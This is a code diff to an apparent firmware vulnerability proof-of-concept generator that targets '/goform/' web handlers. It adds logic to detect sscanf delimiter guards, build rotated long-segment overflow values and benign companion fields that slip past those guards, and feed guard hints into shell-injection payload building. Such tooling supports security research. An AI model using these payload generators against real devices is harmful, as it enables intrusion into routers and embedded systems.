@@ -68,6 +68,65 @@ def payloads(sink_category: str) -> list[str]:
     return PAYLOADS.get(key, DEFAULT_PAYLOAD)
 
 
+def function_request_fields(chains) -> list[str]:
+    """Collect request field names observed across a function's value sources."""
+    fields = []
+    for chain in chains or []:
+        source = chain.get("source") or {}
+        api = str(source.get("api") or "").lower()
+        if "cookie" in api or "header" in api or "getenv" in api:
+            continue
+        if (api not in WEB_GETTERS and "getvar" not in api
+                and "web_get" not in api):
+            continue
+        for argument in source.get("arguments") or []:
+            literal = _literal(argument)
+            if (literal and re.fullmatch(r"[A-Za-z_][A-Za-z0-9_.\-]{0,63}",
+                                         literal)
+                    and literal not in fields):
+                fields.append(literal)
+    return fields
+
+
+def _delimited_guard(guard: str):
+    best = None
+    for match in re.finditer(r'"([^"]*%\[\^([^\]])[^"]*)"', guard):
+        fmt = match.group(1)
+        separator = match.group(2)
+        conversions = re.findall(r'%\[\^[^\]]+\]|%[a-zA-Z]', fmt)
+        if len(conversions) < 2 or separator not in fmt:
+            continue
+        candidate = {"format": fmt, "separator": separator,
+                     "segments": len(conversions)}
+        if best is None or candidate["segments"] > best["segments"]:
+            best = candidate
+    return best
+
+
+def delimited_payloads(segments: int, separator: str = ".",
+                       *, lengths=None, exact_length=None) -> list[str]:
+    """Build dot/other-delimited values with one long component per payload.
+
+    A guard such as ``sscanf(s, "%[^.].%[^.].%[^.].%s", ...) == 4`` rejects
+    all-'A' payloads before the copy.  Rotating the long component across each
+    segment lets the same payload budget reach each parsed destination.
+    """
+    count = max(2, min(int(segments or 2), 8))
+    sep = str(separator or ".")[:1] or "."
+    targets = ([int(exact_length)] if exact_length
+               else list(lengths or (64, 200, 512, 1024, 2048)))
+    letters = "ABCDEFGH"
+    values = []
+    for index, target in enumerate(targets):
+        target = max(int(target), 2 * (count - 1) + 1)
+        other = (count - 1) + (count - 1) * len(sep)
+        long_len = max(1, target - other)
+        parts = [letters[i % len(letters)] for i in range(count)]
+        parts[index % count] = letters[index % len(letters)] * long_len
+        values.append(sep.join(parts))
+    return values
+
+
 def guard_hints(chain: dict) -> dict:
     """从 guard 片段读出"处理器怎么拼命令"：单引号包裹？分号被截断？"""
     g = f"{chain.get('guard') or ''} {chain.get('via') or ''}"
@@ -77,6 +136,7 @@ def guard_hints(chain: dict) -> dict:
         "single_quoted": bool(re.search(r"echo\s+'%s'|'[^']*%s[^']*'", g)),
         "semicolon_cut": bool(re.search(r"!=\s*';'|!=\s*\";\"", g)),
         "exact_length": lengths[0] if lengths and len(set(lengths)) == 1 else None,
+        "delimited": _delimited_guard(g),
     }
 
 
@@ -320,7 +380,8 @@ def guess_path(function: str, uri: str = "") -> str:
     return f"/goform/{function}"
 
 
-def adapt_chain(chain: dict, function: str, address: str = "", page_params=None) -> dict:
+def adapt_chain(chain: dict, function: str, address: str = "", page_params=None,
+                function_fields=None) -> dict:
     """把 Study 链拍平成 fwmap poc.py 认识的形状。"""
     source = chain.get("source") or {}
     sink = chain.get("sink") or {}
@@ -337,6 +398,7 @@ def adapt_chain(chain: dict, function: str, address: str = "", page_params=None)
         "page_params": list(page_params or []),
         "chain_index": chain.get("chain_index"),
         "guard_bypass": chain.get("guard_bypass") or {},
+        "function_fields": list(function_fields or []),
     }
 
 
@@ -383,11 +445,24 @@ def build_requests(chain: dict, endpoint: dict | None = None,
              or guess_param(chain))
     category = str(chain.get("sink_category") or "").lower()
     channel, header = channel_of(chain)
+    hints = guard_hints(chain)
+    delimited = hints.get("delimited")
     companion = {
         str(key): str(value)
         for key, value in (companion_fields or {}).items()
         if str(key).lower() != param.lower()
     }
+    if (channel in ("form", "query") and isinstance(delimited, dict)
+            and delimited.get("segments", 0) >= 2):
+        known = {str(item).lower() for item in chain.get("function_fields") or []}
+        if param.lower() in known:
+            benign = delimited["separator"].join(["1"] * delimited["segments"])
+            for field in chain.get("function_fields") or []:
+                if str(field).lower() == param.lower():
+                    continue
+                if any(str(key).lower() == str(field).lower() for key in companion):
+                    continue
+                companion[str(field)] = benign
     short_value = None
 
     if channel == "action_param":
@@ -407,7 +482,6 @@ def build_requests(chain: dict, endpoint: dict | None = None,
         # MAC 类参数通常先过格式校验：不以 MAC 前缀开头的载荷会被直接拒绝。
         param_name = str(chain.get("source_param") or "").lower()
         prefix = "00:11:22:33:44:55" if "mac" in param_name else "x"
-        hints = guard_hints(chain)
         values = shell_payloads(cmd, hints, prefix=prefix)
         exact = hints.get("exact_length")
         if (short_marker and exact and exact >= 8
@@ -418,7 +492,12 @@ def build_requests(chain: dict, endpoint: dict | None = None,
                 short_value = candidate + " " * (exact - len(candidate))
                 values = [short_value] + values
     else:
-        values = payloads(category)
+        if isinstance(delimited, dict) and delimited.get("segments", 0) >= 2:
+            values = delimited_payloads(
+                delimited["segments"], delimited["separator"],
+                exact_length=hints.get("exact_length"))
+        else:
+            values = payloads(category)
 
     if channel == "header":
         param = header
